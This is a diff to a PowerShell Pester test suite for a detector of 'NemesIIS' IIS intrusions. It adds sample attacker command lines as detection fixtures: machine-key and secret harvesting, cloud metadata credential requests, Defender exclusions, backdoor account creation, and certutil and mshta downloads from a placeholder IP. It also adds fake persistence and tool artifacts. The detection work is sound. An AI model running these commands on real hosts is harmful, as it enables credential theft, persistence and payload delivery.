@@ -469,6 +469,17 @@ Describe 'Attacker commands' {
         @{ Name = 'a registry query for auto-generated keys'; Image = 'C:\Windows\System32\reg.exe'; Command = 'reg query "HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys" /s'; Expected = 'auto-generated machine keys' }
         @{ Name = 'machineKey decryption'; Image = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\aspnet_regiis.exe'; Command = 'aspnet_regiis -pdf system.web/machineKey C:\inetpub\wwwroot'; Expected = 'decryption of the machineKey' }
         @{ Name = 'a machineKey read through appcmd'; Image = 'C:\Windows\System32\inetsrv\appcmd.exe'; Command = 'appcmd list config /section:machineKey'; Expected = 'machineKey configuration' }
+        @{ Name = 'a marker broken up with a caret'; Image = 'C:\Windows\System32\cmd.exe'; Command = 'cmd /c echo NEMESIIS-^CHK & whoami & hostname'; Expected = 'exploit marker' }
+        @{ Name = 'a command wrapper marker'; Image = 'C:\Windows\System32\cmd.exe'; Command = 'cmd.exe /c (ipconfig) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o'; Expected = 'exploit marker' }
+        @{ Name = 'a machine key read through reflection'; Image = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; Command = "powershell -nop -c `"Add-Type -AssemblyName System.Web;`$k=[System.Web.Configuration.WebConfigurationManager]::GetSection('system.web/machineKey')`""; Expected = 'running application' }
+        @{ Name = 'a search for secrets'; Image = 'C:\Windows\System32\findstr.exe'; Command = 'findstr /si /m "connectionString AWS_SECRET_ACCESS_KEY DATABASE_URL" C:\inetpub\*.config'; Expected = 'application secrets|machine keys' }
+        @{ Name = 'a cloud metadata request'; Image = 'C:\Windows\System32\curl.exe'; Command = 'curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/'; Expected = 'cloud instance credentials' }
+        @{ Name = 'a Defender exclusion'; Image = 'C:\ProgramData\pwsh.exe'; Command = 'pwsh.exe -c Add-MpPreference -ExclusionPath C:\ProgramData\netsvc'; Expected = 'Defender exclusion' }
+        @{ Name = 'a new local account'; Image = 'C:\Windows\System32\net.exe'; Command = 'net user svc_iisa1b2c3 Pass123! /add'; Expected = 'local account' }
+        @{ Name = 'an account added to a group'; Image = 'C:\Windows\System32\net.exe'; Command = 'net localgroup "Remote Desktop Users" svc_iisa1b2c3 /add'; Expected = 'local account' }
+        @{ Name = 'a site archived with tar'; Image = 'C:\Windows\System32\tar.exe'; Command = 'tar -cf C:\Windows\Temp\s.tar -C C:\inetpub\wwwroot --exclude=*.dll .'; Expected = 'archived with tar' }
+        @{ Name = 'a certutil download'; Image = 'C:\Windows\System32\certutil.exe'; Command = 'certutil -urlcache -split -f http://203.0.113.9/install-1.bat'; Expected = 'certutil' }
+        @{ Name = 'a remote HTA'; Image = 'C:\Windows\System32\mshta.exe'; Command = 'mshta http://203.0.113.9:9099/inst1234.hta'; Expected = 'HTA' }
     ) {
         Get-NemesIISCommandFinding -Image $Image -CommandLine $Command | Should -Match $Expected
     }
@@ -479,6 +490,9 @@ Describe 'Attacker commands' {
         @{ Name = 'a findstr without key terms'; Image = 'C:\Windows\System32\findstr.exe'; Command = 'findstr /i error C:\logs\app.log' }
         @{ Name = 'a registry query elsewhere'; Image = 'C:\Windows\System32\reg.exe'; Command = 'reg query HKLM\SOFTWARE\Microsoft\Windows' }
         @{ Name = 'only an image'; Image = 'C:\Windows\System32\whoami.exe'; Command = '' }
+        @{ Name = 'tar listing an archive'; Image = 'C:\Windows\System32\tar.exe'; Command = 'tar -tf C:\backup\site.tar' }
+        @{ Name = 'certutil verifying a certificate'; Image = 'C:\Windows\System32\certutil.exe'; Command = 'certutil -verify C:\certs\site.cer' }
+        @{ Name = 'a local mshta file'; Image = 'C:\Windows\System32\mshta.exe'; Command = 'mshta C:\tools\setup.hta' }
     ) {
         Get-NemesIISCommandFinding -Image $Image -CommandLine $Command | Should -Be ''
     }
@@ -545,6 +559,38 @@ Describe 'Persistence' {
             'web shell named like those dropped in NemesIIS intrusions | _vti_a1b2c3.aspx'
         )
         @($found.RecentPages | ForEach-Object { Split-Path $_.Path -Leaf }) | Should -Be @('new.aspx')
+    }
+
+    It 'finds the tooling Acronis TRU reported, and not a lone WinUpdate task' {
+        $root = Join-Path $TestDrive 'acronis'
+        foreach ($folder in @('ProgramData/.k-151.2.181.218_443', 'ProgramData/b', 'Windows/Temp/hdbnljaf-0a1b2c3d', 'Temp/W12345', 'Temp/W999', 'Startup', 'Tasks', 'quiet/Tasks')) {
+            New-Item -ItemType Directory -Force -Path (Join-Path $root $folder) | Out-Null
+        }
+        foreach ($file in @('ProgramData/winsvc.exe', 'ProgramData/pwsh.exe', 'Windows/Temp/p.ps1', 'Windows/Temp/rb.ps1', 'Windows/Temp/nc64.exe', 'Temp/W12345/zoom.exe', 'Temp/W12345/WINMM.dll',
+                'Temp/W999/zoom.exe', 'Startup/WinComponent.lnk', 'Tasks/WinComponent', 'Tasks/WinWatchdog', 'Tasks/WinUpdate', 'quiet/Tasks/WinUpdate')) {
+            Set-Content -LiteralPath (Join-Path $root $file) -Value 'x'
+        }
+        $found = Find-NemesIISPersistence -WindowsTemp (Join-Path $root 'Windows/Temp') -ProgramData (Join-Path $root 'ProgramData') `
+            -TempDir @((Join-Path $root 'Temp')) -StartupDir @((Join-Path $root 'Startup')) -TaskDir (Join-Path $root 'Tasks') -SinceUtc ([datetime]'2026-12-01') `
+            -RunValue @('HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\WinComponent', 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\SecurityHealth') `
+            -LocalAccount @('Administrator', 'svc_iisa1b2c3', 'svc_iis_backup')
+        @($found.Artifacts | ForEach-Object { '{0} | {1}' -f $_.Kind, (Split-Path $_.Path -Leaf) } | Sort-Object) | Should -Be @(
+            'attacker tool in ProgramData | pwsh.exe',
+            'attacker tool in ProgramData | winsvc.exe',
+            'attacker tool in Windows Temp | nc64.exe',
+            'attacker tool in Windows Temp | p.ps1',
+            'attacker tool in Windows Temp | rb.ps1',
+            'cryptominer folder | .k-151.2.181.218_443',
+            'local account named like those created in NemesIIS intrusions | svc_iisa1b2c3',
+            'persistence script in a Startup folder | WinComponent.lnk',
+            'Run value of the self-reinstalling implant | WinComponent',
+            'scheduled task of the self-reinstalling implant | WinComponent',
+            'scheduled task of the self-reinstalling implant | WinUpdate',
+            'scheduled task of the self-reinstalling implant | WinWatchdog',
+            'signed zoom.exe beside a WINMM.dll it side-loads | W12345',
+            'working folder of the password stealer | hdbnljaf-0a1b2c3d'
+        )
+        @((Find-NemesIISPersistence -TaskDir (Join-Path $root 'quiet/Tasks') -SinceUtc ([datetime]'2026-12-01')).Artifacts).Count | Should -Be 0
     }
 
     It 'finds nothing on a clean host' {
